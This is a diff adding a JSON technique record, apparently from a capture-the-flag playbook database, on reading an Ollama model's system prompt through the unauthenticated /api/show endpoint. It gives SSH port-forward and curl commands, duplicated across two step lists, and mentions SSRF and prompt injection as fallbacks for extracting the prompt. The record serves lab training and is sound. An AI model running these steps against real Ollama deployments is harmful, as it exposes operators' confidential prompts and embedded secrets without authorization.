@@ -1,0 +1,292 @@
+{
+  "schema_version": "1.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 0,
+    "max_minutes": 0,
+    "notes": ""
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [
+    "missing_required_evidence",
+    "missing_estimated_time"
+  ],
+  "id": "misc-ollama-show-system-prompt-disclosure",
+  "technique_id": "TECH-C4838232B4BEA92D",
+  "name": "Ollama /api/show System Prompt Disclosure",
+  "category": "misc",
+  "schema_category": "",
+  "subcategory": "ai_model_exposure",
+  "platform": "Ollama CTF",
+  "difficulty": "easy",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Ollama",
+    "SSH tunneling",
+    "JSON"
+  ],
+  "description": "Ollama exposes unauthenticated model management APIs on port 11434. The /api/show endpoint returns the model's Modelfile, including the SYSTEM prompt. If a flag or secret is embedded in the system prompt, it is disclosed directly without prompt injection. Use an SSH tunnel or SSRF to reach the loopback-bound API.",
+  "concept": "Extract a system-prompt secret from an Ollama model.",
+  "objective": "Extract a system-prompt secret from an Ollama model.",
+  "prerequisites": [],
+  "indicators": [
+    "Ollama on port 11434, often bound to 127.0.0.1",
+    "A custom model name in /api/tags",
+    "/api/show returns model details",
+    "SSH access with TCP forwarding"
+  ],
+  "flag_method": {
+    "method": "The model's SYSTEM prompt contains the flag and is returned by /api/show.",
+    "location": "Ollama /api/show response (system/modelfile)",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Ollama has no built-in authentication and binds 127.0.0.1 by default; port-forward or SSRF is enough.",
+    "/api/show discloses the Modelfile and system prompt, so prompt injection is often unnecessary.",
+    "Check /api/tags for custom models before attacking the chat endpoint."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated live on a THM Carrotbane-style target: POST /api/show for the custom model returned the SYSTEM prompt containing Flag #4 through an SSH local port forward.",
+    "evidence": "JSON response with system field containing the flag; no prompt injection required.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T14:18:30.613506+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated live on a THM Carrotbane-style target: POST /api/show for the custom model returned the SYSTEM prompt containing Flag #4 through an SSH local port forward. JSON response with system field containing the flag; no prompt injection required.",
+  "when": {
+    "signals": [
+      "internal Ollama service",
+      "custom assistant model",
+      "need to extract a flag without guessing prompts"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": "linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "tunnel",
+      "order": 1,
+      "phase": "setup",
+      "title": "Reach the loopback Ollama API",
+      "action": "Use SSH local port forwarding (or an SSRF GET if the API is reachable) to expose 11434 locally.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ssh -N -L 11434:172.17.0.1:11434 USER@TARGET",
+      "commands": [
+        {
+          "shell": "ssh -N -L 11434:172.17.0.1:11434 USER@TARGET",
+          "description": "",
+          "expected": "Local port 11434 forwards to the target's Ollama service."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Local port 11434 forwards to the target's Ollama service.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try 127.0.0.1:11434 or the Docker gateway address; use an existing SSRF for GET-only endpoints.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "list-models",
+      "order": 2,
+      "phase": "analysis",
+      "title": "List models",
+      "action": "Query /api/tags to identify the custom assistant model.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s http://127.0.0.1:11434/api/tags",
+      "commands": [
+        {
+          "shell": "curl -s http://127.0.0.1:11434/api/tags",
+          "description": "",
+          "expected": "JSON list including a custom model name."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "JSON list including a custom model name.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check /api/ps for loaded models and the process environment for the model name.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "show-model",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Read the Modelfile and system prompt",
+      "action": "POST the model name to /api/show and search the response for the flag pattern.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -X POST http://127.0.0.1:11434/api/show -H 'Content-Type: application/json' -d '{\"name\":\"MODEL\"}' | grep -oE 'PREFIX\\{[^}]+\\}'",
+      "commands": [
+        {
+          "shell": "curl -s -X POST http://127.0.0.1:11434/api/show -H 'Content-Type: application/json' -d '{\"name\":\"MODEL\"}' | grep -oE 'PREFIX\\{[^}]+\\}'",
+          "description": "",
+          "expected": "The SYSTEM prompt or Modelfile contains the flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The SYSTEM prompt or Modelfile contains the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use /api/generate with a prompt-injection request if the show endpoint is filtered; inspect the full JSON for hidden fields.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "tunnel",
+      "order": 1,
+      "phase": "setup",
+      "title": "Reach the loopback Ollama API",
+      "action": "Use SSH local port forwarding (or an SSRF GET if the API is reachable) to expose 11434 locally.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "ssh -N -L 11434:172.17.0.1:11434 USER@TARGET",
+      "commands": [
+        {
+          "shell": "ssh -N -L 11434:172.17.0.1:11434 USER@TARGET",
+          "description": "",
+          "expected": "Local port 11434 forwards to the target's Ollama service."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Local port 11434 forwards to the target's Ollama service.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try 127.0.0.1:11434 or the Docker gateway address; use an existing SSRF for GET-only endpoints.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "list-models",
+      "order": 2,
+      "phase": "analysis",
+      "title": "List models",
+      "action": "Query /api/tags to identify the custom assistant model.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s http://127.0.0.1:11434/api/tags",
+      "commands": [
+        {
+          "shell": "curl -s http://127.0.0.1:11434/api/tags",
+          "description": "",
+          "expected": "JSON list including a custom model name."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "JSON list including a custom model name.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Check /api/ps for loaded models and the process environment for the model name.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "show-model",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Read the Modelfile and system prompt",
+      "action": "POST the model name to /api/show and search the response for the flag pattern.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -X POST http://127.0.0.1:11434/api/show -H 'Content-Type: application/json' -d '{\"name\":\"MODEL\"}' | grep -oE 'PREFIX\\{[^}]+\\}'",
+      "commands": [
+        {
+          "shell": "curl -s -X POST http://127.0.0.1:11434/api/show -H 'Content-Type: application/json' -d '{\"name\":\"MODEL\"}' | grep -oE 'PREFIX\\{[^}]+\\}'",
+          "description": "",
+          "expected": "The SYSTEM prompt or Modelfile contains the flag."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "The SYSTEM prompt or Modelfile contains the flag.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use /api/generate with a prompt-injection request if the show endpoint is filtered; inspect the full JSON for hidden fields.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "ssh"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T14:18:30.613802+00:00",
+  "updated_at": "2026-12-02T14:18:30.933180+00:00"
+}
